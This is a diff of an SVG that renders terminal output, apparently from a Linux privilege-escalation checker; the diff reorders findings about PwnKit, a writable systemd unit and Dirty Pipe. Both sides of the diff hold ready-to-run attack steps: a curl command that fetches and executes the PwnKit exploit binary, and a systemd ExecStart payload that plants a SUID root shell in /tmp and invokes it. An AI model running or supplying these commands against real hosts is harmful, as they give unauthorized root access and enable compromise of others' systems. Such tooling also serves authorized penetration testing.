@@ -108,28 +108,28 @@
 <text x="16.0" y="1430" fill="#d4d4d4" xml:space="preserve">11. </text>
 <text x="49.6" y="1430" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
 <text x="100.0" y="1430" fill="#d4d4d4" xml:space="preserve"> </text>
-<text x="108.4" y="1430" fill="#ffffff" font-weight="bold" xml:space="preserve">SUID pkexec — likely PwnKit (CVE-2021-4034)</text>
-<text x="469.6" y="1430" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
-<text x="16.0" y="1450" fill="#d4d4d4" xml:space="preserve">   pkexec is SUID; unpatched versions give instant root via PwnKit.</text>
-<text x="16.0" y="1470" fill="#d4d4d4" xml:space="preserve">   ! Check the version is vulnerable (polkit &lt; 0.120 on most distros before Jan 2022).</text>
-<text x="16.0" y="1490" fill="#d4d4d4" xml:space="preserve">      $ # build &amp; run: https://github.com/ly4k/PwnKit</text>
-<text x="16.0" y="1510" fill="#d4d4d4" xml:space="preserve">      $ curl -L -o PwnKit https://github.com/ly4k/PwnKit/releases/latest/download/PwnKit; chmod +x PwnKit; ./PwnKit</text>
-<text x="16.0" y="1530" fill="#d4d4d4" xml:space="preserve">   see https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt</text>
-<text x="16.0" y="1570" fill="#d4d4d4" xml:space="preserve">12. </text>
-<text x="49.6" y="1570" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
-<text x="100.0" y="1570" fill="#d4d4d4" xml:space="preserve"> </text>
-<text x="108.4" y="1570" fill="#ffffff" font-weight="bold" xml:space="preserve">writable systemd unit /etc/systemd/system/backup.service -&gt; root</text>
-<text x="646.0" y="1570" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
-<text x="16.0" y="1590" fill="#d4d4d4" xml:space="preserve">   You can edit /etc/systemd/system/backup.service; point its ExecStart at your payload, then it runs as root when the unit (or its timer) next starts.</text>
-<text x="16.0" y="1610" fill="#d4d4d4" xml:space="preserve">      $ # set in /etc/systemd/system/backup.service:  ExecStart=/bin/bash -c &#x27;cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash&#x27;</text>
-<text x="16.0" y="1630" fill="#d4d4d4" xml:space="preserve">      $ sudo systemctl daemon-reload 2&gt;/dev/null; systemctl start $(basename /etc/systemd/system/backup.service) 2&gt;/dev/null</text>
-<text x="16.0" y="1650" fill="#d4d4d4" xml:space="preserve">      $ # or wait for its trigger, then: /tmp/rootbash -p</text>
-<text x="16.0" y="1690" fill="#d4d4d4" xml:space="preserve">13. </text>
-<text x="49.6" y="1690" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
-<text x="100.0" y="1690" fill="#d4d4d4" xml:space="preserve"> </text>
-<text x="108.4" y="1690" fill="#ffffff" font-weight="bold" xml:space="preserve">Kernel may be vulnerable to Dirty Pipe (CVE-2022-0847)</text>
-<text x="562.0" y="1690" fill="#d4d4d4" xml:space="preserve">  (possible)</text>
-<text x="16.0" y="1710" fill="#d4d4d4" xml:space="preserve">   Kernel 5.11.0-37-generic is in the Dirty Pipe range; overwrite read-only files (e.g. /etc/passwd) as any user.</text>
-<text x="16.0" y="1730" fill="#d4d4d4" xml:space="preserve">   ! Patched in 5.16.11 / 5.15.25 / 5.10.102 — verify the exact point release.</text>
-<text x="16.0" y="1750" fill="#d4d4d4" xml:space="preserve">   see https://dirtypipe.cm4all.com/</text>
+<text x="108.4" y="1430" fill="#ffffff" font-weight="bold" xml:space="preserve">writable systemd unit /etc/systemd/system/backup.service -&gt; root</text>
+<text x="646.0" y="1430" fill="#d4d4d4" xml:space="preserve">  (likely)</text>
+<text x="16.0" y="1450" fill="#d4d4d4" xml:space="preserve">   You can edit /etc/systemd/system/backup.service; point its ExecStart at your payload, then it runs as root when the unit (or its timer) next starts.</text>
+<text x="16.0" y="1470" fill="#d4d4d4" xml:space="preserve">      $ # set in /etc/systemd/system/backup.service:  ExecStart=/bin/bash -c &#x27;cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash&#x27;</text>
+<text x="16.0" y="1490" fill="#d4d4d4" xml:space="preserve">      $ sudo systemctl daemon-reload 2&gt;/dev/null; systemctl start $(basename /etc/systemd/system/backup.service) 2&gt;/dev/null</text>
+<text x="16.0" y="1510" fill="#d4d4d4" xml:space="preserve">      $ # or wait for its trigger, then: /tmp/rootbash -p</text>
+<text x="16.0" y="1550" fill="#d4d4d4" xml:space="preserve">12. </text>
+<text x="49.6" y="1550" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="100.0" y="1550" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="108.4" y="1550" fill="#ffffff" font-weight="bold" xml:space="preserve">Kernel may be vulnerable to Dirty Pipe (CVE-2022-0847)</text>
+<text x="562.0" y="1550" fill="#d4d4d4" xml:space="preserve">  (possible)</text>
+<text x="16.0" y="1570" fill="#d4d4d4" xml:space="preserve">   Kernel 5.11.0-37-generic is in the Dirty Pipe range; overwrite read-only files (e.g. /etc/passwd) as any user.</text>
+<text x="16.0" y="1590" fill="#d4d4d4" xml:space="preserve">   ! Patched in 5.16.11 / 5.15.25 / 5.10.102 — verify the exact point release.</text>
+<text x="16.0" y="1610" fill="#d4d4d4" xml:space="preserve">   see https://dirtypipe.cm4all.com/</text>
+<text x="16.0" y="1650" fill="#d4d4d4" xml:space="preserve">13. </text>
+<text x="49.6" y="1650" fill="#ff6b6b" xml:space="preserve">[HIGH]</text>
+<text x="100.0" y="1650" fill="#d4d4d4" xml:space="preserve"> </text>
+<text x="108.4" y="1650" fill="#ffffff" font-weight="bold" xml:space="preserve">SUID pkexec — check for PwnKit (CVE-2021-4034)</text>
+<text x="494.8" y="1650" fill="#d4d4d4" xml:space="preserve">  (possible)</text>
+<text x="16.0" y="1670" fill="#d4d4d4" xml:space="preserve">   pkexec is SUID. Unpatched versions (polkit &lt; 0.120, most distros before Jan 2022) give instant root via PwnKit; confirm the version before relying on it.</text>
+<text x="16.0" y="1690" fill="#d4d4d4" xml:space="preserve">   ! Check the version is vulnerable (polkit &lt; 0.120 on most distros before Jan 2022).</text>
+<text x="16.0" y="1710" fill="#d4d4d4" xml:space="preserve">      $ # build &amp; run: https://github.com/ly4k/PwnKit</text>
+<text x="16.0" y="1730" fill="#d4d4d4" xml:space="preserve">      $ curl -L -o PwnKit https://github.com/ly4k/PwnKit/releases/latest/download/PwnKit; chmod +x PwnKit; ./PwnKit</text>
+<text x="16.0" y="1750" fill="#d4d4d4" xml:space="preserve">   see https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt</text>
 </svg>
